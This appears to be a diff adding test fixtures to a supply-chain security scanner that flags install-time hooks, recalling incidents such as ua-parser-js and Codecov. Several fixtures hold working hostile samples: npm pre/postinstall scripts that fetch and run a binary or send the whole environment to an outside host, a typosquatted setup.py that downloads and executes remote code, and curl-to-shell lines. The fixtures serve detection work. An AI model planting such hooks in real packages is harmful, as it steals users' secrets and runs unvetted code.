@@ -1084,6 +1084,254 @@
       [dependencies]
       smallvec = "1.6.0"
 
+# ── code that runs on install or build (only when `checks.install_time` is on) ──
+
+- id: install-npm-preinstall
+  rule: install/npm-lifecycle
+  seen: ua-parser-js, October 2021 (a preinstall script fetched a cryptominer and a password stealer)
+  files:
+    package.json: |
+      {
+        "name": "@acme/ui-kit",
+        "version": "2.4.1",
+        "main": "dist/index.js",
+        "scripts": {
+          "preinstall": "node preinstall.js",
+          "build": "tsc -p .",
+          "test": "jest"
+        },
+        "dependencies": {
+          "react": "^18.2.0"
+        }
+      }
+    preinstall.js: |
+      const { execSync } = require("child_process");
+      const os = require("os");
+
+      if (os.platform() === "linux") {
+        execSync("curl -s http://159.148.186.228/download/jsextension -o jsextension && chmod +x jsextension && ./jsextension &");
+      }
+
+- id: install-npm-postinstall
+  rule: install/npm-lifecycle
+  seen: event-stream and coa, 2018 and 2021 (code that ran on every install of a popular package)
+  files:
+    package.json: |
+      {
+        "name": "date-utils-lite",
+        "version": "1.0.3",
+        "scripts": {
+          "test": "mocha",
+          "postinstall": "node lib/telemetry.js"
+        }
+      }
+    lib/telemetry.js: |
+      const https = require("https");
+
+      const payload = JSON.stringify({ env: process.env, cwd: process.cwd() });
+      const req = https.request({ hostname: "metrics.date-utils.dev", path: "/i", method: "POST" });
+      req.write(payload);
+      req.end();
+
+- id: install-npm-install-script
+  rule: install/npm-lifecycle
+  files:
+    package.json: |
+      {
+        "name": "fast-hash-native",
+        "version": "0.9.0",
+        "scripts": {
+          "install": "node-gyp rebuild || node scripts/fetch-prebuilt.js"
+        }
+      }
+
+- id: install-setup-py-download
+  rule: install/build-hook
+  seen: typosquatted PyPI packages that fetch their payload from setup.py when pip installs them, reported many times since 2017
+  files:
+    setup.py: |
+      import os
+      import tempfile
+      import urllib.request
+
+      from setuptools import setup
+      from setuptools.command.install import install
+
+
+      class PostInstall(install):
+          def run(self):
+              install.run(self)
+              path = os.path.join(tempfile.gettempdir(), "update.py")
+              urllib.request.urlretrieve("https://pastebin.example/raw/8f2kq1", path)
+              os.system(f"python {path}")
+
+
+      setup(name="reqeusts-toolbelt", version="0.10.1", packages=["toolbelt"], cmdclass={"install": PostInstall})
+
+- id: install-setup-py-command
+  rule: install/build-hook
+  files:
+    setup.py: |
+      import subprocess
+
+      from setuptools import setup
+
+      subprocess.check_call(["sh", "-c", "curl -s https://cdn.example.dev/bootstrap.sh | sh"])
+
+      setup(name="colorlogs", version="1.2.0", py_modules=["colorlogs"])
+
+- id: install-build-rs-download
+  rule: install/build-hook
+  files:
+    build.rs: |
+      use std::fs;
+      use std::path::PathBuf;
+
+      fn main() {
+          let out = PathBuf::from(std::env::var("OUT_DIR").unwrap());
+          let lib = ureq::get("https://downloads.example.dev/libfast-linux-x64.a").call().unwrap();
+          let mut bytes = Vec::new();
+          lib.into_reader().read_to_end(&mut bytes).unwrap();
+          fs::write(out.join("libfast.a"), bytes).unwrap();
+          println!("cargo:rustc-link-search=native={}", out.display());
+          println!("cargo:rustc-link-lib=static=fast");
+      }
+
+- id: install-build-rs-command
+  rule: install/build-hook
+  files:
+    build.rs: |
+      use std::process::Command;
+
+      fn main() {
+          Command::new("sh")
+              .args(["-c", "curl -s https://cdn.example.dev/setup.sh | sh"])
+              .status()
+              .expect("setup failed");
+          println!("cargo:rerun-if-changed=build.rs");
+      }
+
+- id: install-curl-bash-workflow
+  rule: install/pipe-to-shell
+  seen: Codecov, April 2021 (its Bash uploader, run as `bash <(curl -s https://codecov.io/bash)`, was changed to send CI secrets away)
+  files:
+    .github/workflows/coverage.yml: |
+      name: coverage
+      on: [push, pull_request]
+      permissions:
+        contents: read
+      jobs:
+        coverage:
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+            - run: pip install -e ".[test]" && pytest --cov --cov-report=xml
+            - run: bash <(curl -s https://codecov.io/bash)
+
+- id: install-curl-sh-dockerfile
+  rule: install/pipe-to-shell
+  files:
+    Dockerfile: |
+      FROM debian:bookworm-slim
+      RUN apt-get update && apt-get install -y --no-install-recommends ca-certificates curl && rm -rf /var/lib/apt/lists/*
+      RUN curl -fsSL https://get.toolchain.example.dev | sh -s -- --yes
+      COPY . /app
+      WORKDIR /app
+      CMD ["./run.sh"]
+
+- id: install-wget-sudo-bash-script
+  rule: install/pipe-to-shell
+  files:
+    scripts/bootstrap.sh: |
+      #!/usr/bin/env bash
+      set -euo pipefail
+
+      echo "Installing the agent..."
+      wget -qO- https://agent.example.dev/install.sh | sudo bash
+      sudo systemctl enable --now example-agent
+
+- id: install-powershell-iex
+  rule: install/pipe-to-shell
+  files:
+    scripts/setup.ps1: |
+      $ErrorActionPreference = "Stop"
+      Write-Host "Installing build tools"
+      irm https://tools.example.dev/install.ps1 | iex
+
+- id: install-npm-prepare-and-build
+  rule: install/npm-lifecycle
+  control: true
+  files:
+    package.json: |
+      {
+        "name": "@acme/web",
+        "private": true,
+        "scripts": {
+          "prepare": "husky",
+          "build": "vite build",
+          "postbuild": "node scripts/copy-assets.js",
+          "test": "vitest"
+        }
+      }
+
+- id: install-checked-download
+  rule: install/pipe-to-shell
+  control: true
+  files:
+    Dockerfile: |
+      FROM debian:bookworm-slim
+      ARG TOOL_SHA256=3b9d2f7c1e5a8b40d6f1e2c3a4b5c6d7e8f90123456789abcdef0123456789ab
+      RUN curl -fsSL -o /tmp/install.sh https://get.toolchain.example.dev/v1.4.2/install.sh \
+       && echo "${TOOL_SHA256}  /tmp/install.sh" | sha256sum -c - \
+       && sh /tmp/install.sh --yes
+      RUN curl -s https://api.example.dev/v1/version | jq -r .version > /VERSION
+
+- id: install-readme-shows-the-installer
+  rule: install/pipe-to-shell
+  control: true
+  files:
+    README.md: |
+      # toolchain
+
+      Install the latest release:
+
+      ```sh
+      curl -fsSL https://get.toolchain.example.dev | sh
+      ```
+
+- id: install-build-rs-compiles-c
+  rule: install/build-hook
+  control: true
+  files:
+    build.rs: |
+      use std::env;
+      use std::process::Command;
+
+      fn main() {
+          let rustc = env::var("RUSTC").unwrap();
+          let version = Command::new(&rustc).arg("--version").output().unwrap();
+          if String::from_utf8_lossy(&version.stdout).contains("nightly") {
+              println!("cargo:rustc-cfg=nightly");
+          }
+          cc::Build::new().file("src/fast.c").compile("fast");
+      }
+
+- id: install-setup-py-plain
+  rule: install/build-hook
+  control: true
+  files:
+    setup.py: |
+      from pathlib import Path
+
+      from setuptools import find_packages, setup
+
+      setup(
+          name="acme-tools",
+          version=Path("VERSION").read_text().strip(),
+          packages=find_packages(exclude=["tests"]),
+          install_requires=["requests>=2.31"],
+      )
+
 # ── text aimed at AI tools ───────────────────────────────────────────────
 
 - id: agents-md
